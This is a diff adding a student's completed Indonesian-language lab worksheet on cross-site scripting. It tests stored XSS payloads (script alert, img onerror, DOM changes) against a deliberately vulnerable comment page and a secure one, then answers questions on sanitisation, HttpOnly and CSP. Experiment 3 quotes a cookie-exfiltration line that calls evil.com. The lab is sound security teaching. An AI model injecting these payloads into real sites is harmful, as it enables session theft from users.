@@ -1,0 +1,72 @@
+### **Eksperimen 1: Stored XSS Attack**
+
+1. Buka `vulnerable.html`
+2. Di form komentar, masukkan:
+   - Nama: `Hacker`
+   - Komentar: `<script>alert('XSS!')</script>`
+3. Klik "Kirim Komentar"
+4. **Catat:** Apa yang terjadi? terdapat komentar baru di kolom komentar.
+
+### **Eksperimen 2: Image Tag XSS**
+
+1. Masih di `vulnerable.html`
+2. Coba payload ini sebagai komentar:
+   - `<img src="x" onerror="alert('XSS via img!')">`
+3. **Catat:** Kenapa ini bekerja padahal tidak ada tag `<script>`?
+
+### **Eksperimen 3: Cookie Stealing Simulation**
+
+1. Di `vulnerable.html`, masukkan komentar:
+   - `<img src="x" onerror="alert('Cookie: ' + document.cookie)">`
+2. **Catat:** Cookie apa yang muncul di alert?
+3. **Refleksi:** Jika attacker mengganti `alert()` dengan `fetch('https://evil.com?cookie=' + document.cookie)`, apa yang akan terjadi?
+
+### **Eksperimen 4: DOM Manipulation**
+
+1. Coba payload ini:
+   - `<img src="x" onerror="document.body.style.background='red'">`
+2. **Catat:** Apa yang berubah di halaman? terdapat img di komentar dan background menjadi merah.
+
+### **Eksperimen 5: Versi Secure**
+
+1. Buka `secure.html`
+2. Coba SEMUA payload dari Eksperimen 1-4
+3. **Catat:** Apa yang berbeda? Apakah XSS berhasil? semua komentar terkirim dan tersimpan di komentar, dan tidak langsung terhapus, tetapi di komentar tidak menampilkan img.
+
+### **Eksperimen 6: Bandingkan Kode**
+
+Perhatikan perbedaan kode antara vulnerable dan secure:
+
+```
+// VULNERABLE
+container.innerHTML = `<div>${userInput}</div>`;
+
+// SECURE
+const div = document.createElement('div');
+div.textContent = userInput;
+container.appendChild(div);
+```
+
+**Pertanyaan:** Jelaskan dengan kata-kata sendiri mengapa versi secure tidak vulnerable terhadap XSS.
+
+## **Pertanyaan Refleksi**
+
+1. **Mengapa `<img onerror>` bisa menjalankan JavaScript?**
+   Karena atribut HTML event seperti onerror secara default dieksekusi sebagai JavaScript oleh browser.
+   Ketika gambar gagal dimuat, event onerror dipicu dan kode di dalamnya dijalankan.
+2. **Apa perbedaan antara Stored XSS dan Reflected XSS dari perspektif attacker?**
+   | Aspek | Stored XSS | Reflected XSS |
+   | -------------- | --------------------------------- | ------------------------- |
+   | Lokasi payload | Disimpan di server (DB, komentar) | Ada di request (URL/form) |
+   | Persistensi | Permanen | Sementara |
+   | Target | Banyak user | Satu user per exploit |
+   | Usaha attacker | Sekali injeksi | Harus memancing korban |
+   | Dampak | Tinggi | Menengah |
+3. **Mengapa HttpOnly cookie penting dalam konteks XSS?**
+   Karena HttpOnly mencegah JavaScript mengakses cookie
+4. **Jika kamu perlu menampilkan rich text (dengan formatting), bagaimana caranya agar tetap aman?**
+   Whitelist HTML tag yang boleh (<b>, <i>, <p>, <ul>)
+   Hapus atribut berbahaya (onerror, onclick, style)
+   Gunakan HTML sanitizer library
+5. **Apa kegunaan Content Security Policy (CSP) header?**
+   CSP membatasi sumber yang boleh menjalankan script di browser.
